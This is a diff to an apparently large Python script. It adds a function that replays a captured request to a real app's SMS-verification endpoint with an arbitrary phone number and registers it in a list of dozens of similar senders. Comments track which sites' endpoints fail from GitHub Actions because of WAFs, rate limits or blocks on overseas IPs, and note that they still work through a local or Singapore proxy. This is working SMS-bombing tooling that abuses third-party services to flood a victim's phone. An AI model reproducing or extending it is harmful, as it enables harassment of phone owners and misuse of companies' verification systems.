@@ -4875,4 +4875,50 @@ def gzygxy(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [zzycn, tmsbuk, wangxinyun, jd100, winechun, bingchuan, guaguaiot, badianyike, game9377, matefix, unipus, qijulive, huace, xiezuocat, sdbao, mysmp, sdyts, dingdong, niuxuezhang, igetcool, airdoc, uqbike, top8341, zaiguahao, lvcchong, jswxjy, fanzhi, yunlizhi, csice, baicaidi, saechina, ddwj, tiangong, lddgo, sfexpress, shifou, mpsj, lsym, ip31061, tengyueda, jixiang, hanvon, aww5, ip124, qlbeoka, chexiang, lawhelp, jiuchao, yuanjiao, ufans, gzygxy]  # etcjz 已下线：Actions 云端 ConnectTimeout（qtzl.etcjz.cn）×2，本地/新加坡代理 200 code=0 发送成功  # scjt 已下线：Actions 云端返回 HTML（WAF） ×2，本地/新加坡代理 200 code=2000 发送成功  # youton 已下线：Actions 云端 DNS NameResolutionError（pay.youtonwangluo.cn 解析失败）×2  # job5156 已下线：Actions 云端返回 HTML（本地/新加坡代理 200 发送短信验证码成功），云跑不通  # apex4u 已下线：国外站（孟加拉 Apex Footwear，api.apex4u.com），用户 12-26 要求移除  # gsxetc 已下线：Actions 云端 ConnectionError RemoteDisconnected ×2（本地/新加坡代理 200 发送成功），云跑不通  # gexing 已下线：Actions 云端 ConnectTimeout（gxsjl.ge-xing.cn:32004）×2，本地/新加坡代理 200 可发码  # weiyu 已下线：云端首次 code=400 请先输入手机号（json 误发），改 data 表单后云端返回 System Error HTML 页；本地/新加坡代理 200 成功，云跑不通  # eyes 已下线：Actions 云端 code=20069「请更换网络环境」×2（本地/新加坡代理 200 可发码），海外 IP 不可达  # supor 已下线：Actions 云端返回 code=500「似乎有点小问题」（本地/新加坡代理 200 成功），云跑不通  # qibing 已下线：Actions 云端 code=1050「平台暂不对海外用户提供服务」（本地/新加坡代理 200 可发码，海外 IP 不可达）  # chint 已下线：Actions 云端 ConnectTimeout（taichi.chint.com:6443 端口），本地/新加坡代理 200 可发码  # weimob 复测仍 data.rs=2（云端）  # m95303 已下线：Actions 云端 ReadTimeout（本地/新加坡代理 200 可发码），云跑不通  # xz110 已下线：Actions 云端 ReadTimeout（25s/45s 均超时；本地/新加坡代理 200 可发码），云跑不通  # weimob 已下线：Actions 云端 data.rs=2（本地/新加坡代理 rs=1 成功、12345 rs=0），云跑不通  # pwma 已下线：Actions 云端 ConnectionError RemoteDisconnected（本地/新加坡代理 200 可发码，加 Chrome UA 重试仍断），云跑不通  # ddzuwu 已下线：Actions 云端返回 status=success code=201「请求环境不安全，禁止访问」（本地/新加坡代理 200 可发码），云跑不通  # chetuoche 已下线：Actions 云端返回 /_guard/html.js 人机校验页（本地/新加坡代理 200 可发码），云跑不通  # hellobike 已下线：Actions 云端返回 code=150 访问受限（本地/新加坡代理 200 可发码），云跑不通  # m120 已下线：Actions 云端空响应（本地/新加坡代理 200 可发码），云跑不通  # fesco 已下线：Actions 云端返回 source 参数为 null 的 500（本地/新加坡代理 200 可发码），云跑不通  # miaozo 已下线：Actions 云端返回 SMS_NAME_REQUIRE（本地/新加坡代理 200 可发码），云跑不通  # homedoctor 已下线：Actions 云端返回 HTML 拦截页（本地/新加坡代理 200 可发码），云跑不通  # wandao 已下线：Actions 云端 API 返回 403 Forbidden WAF（本地/新加坡代理 200 可发码；带 Referer/Origin 重试仍 403），云跑不通  # btbzwap 已下线：Actions 云端 ConnectTimeout（8092 端口连不上；本地/新加坡代理 200 可发码），云跑不通  # rsks 已下线：Actions 云端返回 WAF HTML 页（本地 state=200 发送成功，云端被 WAF 拦），云跑不通  # sichuanair 已下线：Actions 云端回 E-02-03-002 please send sms later（IP 频控）  # shippingchina 已下线：GitHub runner 连它 ConnectTimeout（本地/新加坡代理/check-host 都 200）；dzsc 已下线：dzsc.com 在 GitHub runner（海外 IP）持续 ConnectTimeout，云端跑不通，函数代码保留
+def yeshi(tab, browser, phone, dry_run=True):
+    """夜视（api.yeshi.me）短信接口（2026-12-26 实测）
+
+    来自 GitHub `jie240/sms-load-text` 的短信测压.py 捕获重放，纯 HTTP POST、无图形码。
+    """
+    import json as _json
+
+    import requests
+
+    headers = {"os": "1", "channel": "vivo", "appVersion": "1.3.8", "Authorization": "", "deviceId": "4b3b13eb-7eb2-4c09-983c-b217974c6d6b", "Content-Type": "application/json; charset=UTF-8", "Host": "api.yeshi.me", "Connection": "Keep-Alive", "Accept-Encoding": "gzip", "User-Agent": "okhttp/5.1.0"}
+    url = 'https://api.yeshi.me/yeshi/v1/sms/sendSmsVerify'
+    payload = _json.loads("{\"bizCode\": \"foresightx_login\", \"phone\": \"19900000000\"}".replace("19900000000", phone))
+    qparams = None
+
+    sess = requests.Session()
+    sess.trust_env = False
+
+    if dry_run:
+        try:
+            r = sess.get('https://api.yeshi.me/', timeout=(8, 20), verify=False)
+            logger.info(f'夜视 dry-run 站点状态 {r.status_code}')
+        except Exception as e:
+            logger.info(f'夜视 dry-run 异常 {type(e).__name__}')
+        return None
+
+    try:
+        r = sess.request('POST', url, params=qparams, json=payload, headers=headers, timeout=(8, 25), verify=False)
+    except Exception as e:
+        logger.info(f'夜视失败：请求异常 {type(e).__name__}: {e}')
+        return None
+    text = (r.text or "").strip()
+    logger.info(f'----夜视{mask_phone(phone)}----：{text[:160]}')
+    try:
+        j = r.json()
+    except Exception:
+        j = None
+    try:
+        ok = j is not None and j.get('success') is True
+    except Exception:
+        ok = False
+    if ok:
+        return text
+    logger.info(f'夜视：发送失败 {str(j)[:120]}')
+    return None
+
+
+FUNCTIONS = [zzycn, tmsbuk, wangxinyun, jd100, winechun, bingchuan, guaguaiot, badianyike, game9377, matefix, unipus, qijulive, huace, xiezuocat, sdbao, mysmp, sdyts, dingdong, niuxuezhang, igetcool, airdoc, uqbike, top8341, zaiguahao, lvcchong, jswxjy, fanzhi, yunlizhi, csice, baicaidi, saechina, ddwj, tiangong, lddgo, sfexpress, shifou, mpsj, lsym, ip31061, tengyueda, jixiang, hanvon, aww5, ip124, qlbeoka, chexiang, lawhelp, jiuchao, yuanjiao, ufans, yeshi]  # gzygxy 已下线：Actions 云端 errorCode=1005036 访问异常被拦截 ×2，本地/新加坡代理 200 成功  # etcjz 已下线：Actions 云端 ConnectTimeout（qtzl.etcjz.cn）×2，本地/新加坡代理 200 code=0 发送成功  # scjt 已下线：Actions 云端返回 HTML（WAF） ×2，本地/新加坡代理 200 code=2000 发送成功  # youton 已下线：Actions 云端 DNS NameResolutionError（pay.youtonwangluo.cn 解析失败）×2  # job5156 已下线：Actions 云端返回 HTML（本地/新加坡代理 200 发送短信验证码成功），云跑不通  # apex4u 已下线：国外站（孟加拉 Apex Footwear，api.apex4u.com），用户 12-26 要求移除  # gsxetc 已下线：Actions 云端 ConnectionError RemoteDisconnected ×2（本地/新加坡代理 200 发送成功），云跑不通  # gexing 已下线：Actions 云端 ConnectTimeout（gxsjl.ge-xing.cn:32004）×2，本地/新加坡代理 200 可发码  # weiyu 已下线：云端首次 code=400 请先输入手机号（json 误发），改 data 表单后云端返回 System Error HTML 页；本地/新加坡代理 200 成功，云跑不通  # eyes 已下线：Actions 云端 code=20069「请更换网络环境」×2（本地/新加坡代理 200 可发码），海外 IP 不可达  # supor 已下线：Actions 云端返回 code=500「似乎有点小问题」（本地/新加坡代理 200 成功），云跑不通  # qibing 已下线：Actions 云端 code=1050「平台暂不对海外用户提供服务」（本地/新加坡代理 200 可发码，海外 IP 不可达）  # chint 已下线：Actions 云端 ConnectTimeout（taichi.chint.com:6443 端口），本地/新加坡代理 200 可发码  # weimob 复测仍 data.rs=2（云端）  # m95303 已下线：Actions 云端 ReadTimeout（本地/新加坡代理 200 可发码），云跑不通  # xz110 已下线：Actions 云端 ReadTimeout（25s/45s 均超时；本地/新加坡代理 200 可发码），云跑不通  # weimob 已下线：Actions 云端 data.rs=2（本地/新加坡代理 rs=1 成功、12345 rs=0），云跑不通  # pwma 已下线：Actions 云端 ConnectionError RemoteDisconnected（本地/新加坡代理 200 可发码，加 Chrome UA 重试仍断），云跑不通  # ddzuwu 已下线：Actions 云端返回 status=success code=201「请求环境不安全，禁止访问」（本地/新加坡代理 200 可发码），云跑不通  # chetuoche 已下线：Actions 云端返回 /_guard/html.js 人机校验页（本地/新加坡代理 200 可发码），云跑不通  # hellobike 已下线：Actions 云端返回 code=150 访问受限（本地/新加坡代理 200 可发码），云跑不通  # m120 已下线：Actions 云端空响应（本地/新加坡代理 200 可发码），云跑不通  # fesco 已下线：Actions 云端返回 source 参数为 null 的 500（本地/新加坡代理 200 可发码），云跑不通  # miaozo 已下线：Actions 云端返回 SMS_NAME_REQUIRE（本地/新加坡代理 200 可发码），云跑不通  # homedoctor 已下线：Actions 云端返回 HTML 拦截页（本地/新加坡代理 200 可发码），云跑不通  # wandao 已下线：Actions 云端 API 返回 403 Forbidden WAF（本地/新加坡代理 200 可发码；带 Referer/Origin 重试仍 403），云跑不通  # btbzwap 已下线：Actions 云端 ConnectTimeout（8092 端口连不上；本地/新加坡代理 200 可发码），云跑不通  # rsks 已下线：Actions 云端返回 WAF HTML 页（本地 state=200 发送成功，云端被 WAF 拦），云跑不通  # sichuanair 已下线：Actions 云端回 E-02-03-002 please send sms later（IP 频控）  # shippingchina 已下线：GitHub runner 连它 ConnectTimeout（本地/新加坡代理/check-host 都 200）；dzsc 已下线：dzsc.com 在 GitHub runner（海外 IP）持续 ConnectTimeout，云端跑不通，函数代码保留
